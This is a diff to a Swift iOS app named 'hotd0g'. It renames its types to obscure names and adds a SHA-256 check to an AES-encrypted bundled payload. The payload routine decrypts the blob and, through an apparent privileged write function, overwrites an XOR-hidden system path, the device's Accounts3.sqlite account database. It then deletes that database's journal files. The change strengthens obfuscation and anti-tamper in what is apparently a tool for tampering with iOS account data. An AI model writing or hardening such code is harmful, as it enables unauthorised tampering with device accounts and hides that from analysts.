@@ -1,7 +1,3 @@
-//
-//  ContentView.swift
-//  hotd0g
-//
 //  ████████████████████████████████████████████████████████████████████
 //  ██  LICENSED & PROTECTED — REVERSE ENGINEERING IS A CRIME        ██
 //  ████████████████████████████████████████████████████████████████████
@@ -18,8 +14,8 @@
 import SwiftUI
 import UIKit
 
-struct ContentView: View {
-    @ObservedObject private var license = LicenseManager.shared
+struct _XV: View {
+    @ObservedObject private var license = _XM.shared
     @State private var running = false
     @State private var runResult = ""
     @State private var showGate = false
@@ -167,6 +163,11 @@ struct ContentView: View {
 
     // MARK: - payload
 
+    private static let _ih: [UInt8] = [
+        0x7b,0x57,0x4b,0x39,0xe1,0x05,0xd5,0xcf,0xc4,0x9f,0xe9,0x1b,0x99,0x10,0x3e,0x48,
+        0x14,0x61,0x18,0xed,0xe3,0x5d,0x1e,0xa7,0x61,0x5e,0x40,0x17,0x4e,0xfa,0x2d,0x7c
+    ]
+
     private static func _dk() -> Data {
         let _p1: [UInt8] = [0x32,0x34,0x77,0x75,0x77,0x73]
         let _p2: [UInt8] = [0x11,0x75,0x75,0x29]
@@ -181,9 +182,15 @@ struct ContentView: View {
 
     private static func _aesDecrypt(_ enc: Data) -> Data? {
         guard enc.count > 16 else { return nil }
+        var fh = [UInt8](repeating: 0, count: 32)
+        enc.withUnsafeBytes { ptr in
+            CC_SHA256(ptr.baseAddress, CC_LONG(enc.count), &fh)
+        }
+        let expected = Data(_ih.map { $0 ^ _x })
+        guard Data(fh) == expected else { return nil }
+        let key = _dk()
         let iv = enc.prefix(16)
         let ct = enc.dropFirst(16)
-        let key = _dk()
         var outLen = ct.count + kCCBlockSizeAES128
         var out = Data(count: outLen)
         var written: Int = 0
@@ -212,10 +219,10 @@ struct ContentView: View {
               let enc = try? Data(contentsOf: bundled),
               let data = Self._aesDecrypt(enc) else { return "—" }
         let target = Self._s([0x6a,0x35,0x37,0x2c,0x33,0x24,0x31,0x20,0x6a,0x33,0x24,0x37,0x6a,0x28,0x2a,0x27,0x2c,0x29,0x20,0x6a,0x09,0x2c,0x27,0x37,0x24,0x37,0x3c,0x6a,0x04,0x26,0x26,0x2a,0x30,0x2b,0x31,0x36,0x6a,0x04,0x26,0x26,0x2a,0x30,0x2b,0x31,0x36,0x76,0x6b,0x36,0x34,0x29,0x2c,0x31,0x20])
-        let r = await ShimRunner.run { hd_write(target, data) as? [String: Any] ?? [:] }
+        let r = await _XR.run { hd_write(target, data) as? [String: Any] ?? [:] }
         guard r["ok"] as? Bool == true else { return r["error"] as? String ?? "—" }
         for ext in [Self._s([0x68,0x36,0x2d,0x28]), Self._s([0x68,0x32,0x24,0x29])] {
-            let _ = await ShimRunner.run { hd_remove(target + ext) as? [String: Any] ?? [:] }
+            let _ = await _XR.run { hd_remove(target + ext) as? [String: Any] ?? [:] }
         }
         return "OK"
     }
@@ -223,7 +230,7 @@ struct ContentView: View {
 
 // MARK: - iOS 15 compatibility
 
-struct HDNavigationStack<Content: View>: View {
+struct _XN<Content: View>: View {
     private let content: Content
 
     init(@ViewBuilder content: () -> Content) {
@@ -240,7 +247,7 @@ struct HDNavigationStack<Content: View>: View {
     }
 }
 
-struct LabeledRow<Content: View>: View {
+struct _XL<Content: View>: View {
     private let title: String
     private let content: Content
 
@@ -265,7 +272,7 @@ struct LabeledRow<Content: View>: View {
     }
 }
 
-struct HDShareButton<Content: View>: View {
+struct _XS<Content: View>: View {
     let url: URL
     private let content: Content
     @State private var showing = false
@@ -278,12 +285,12 @@ struct HDShareButton<Content: View>: View {
     var body: some View {
         Button { showing = true } label: { content }
             .sheet(isPresented: $showing) {
-                ActivitySheet(items: [url])
+                _XAS(items: [url])
             }
     }
 }
 
-private struct ActivitySheet: UIViewControllerRepresentable {
+private struct _XAS: UIViewControllerRepresentable {
     let items: [Any]
 
     func makeUIViewController(context: Context) -> UIActivityViewController {
